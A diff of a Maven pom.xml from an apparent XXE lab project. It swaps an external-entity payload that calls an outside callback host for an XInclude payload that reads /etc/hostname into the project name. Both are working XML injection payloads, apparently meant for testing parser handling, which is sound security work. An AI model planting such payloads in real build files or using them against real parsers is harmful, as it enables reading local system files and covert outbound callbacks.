@@ -1,11 +1,10 @@
 <?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE project [<!ENTITY xxe SYSTEM "http://cb.lagfox.com/xxe-20261220-1149">]>
-<project>
+<project xmlns:xi="http://www.w3.org/2001/XInclude">
   <modelVersion>4.0.0</modelVersion>
   <groupId>lab</groupId>
   <artifactId>xxe</artifactId>
   <version>1.0</version>
-  <name>&xxe;</name>
+  <name><xi:include href="file:///etc/hostname" parse="text"/></name>
   <dependencies>
     <dependency><groupId>org.a</groupId><artifactId>a</artifactId><version>1.0</version></dependency>
   </dependencies>
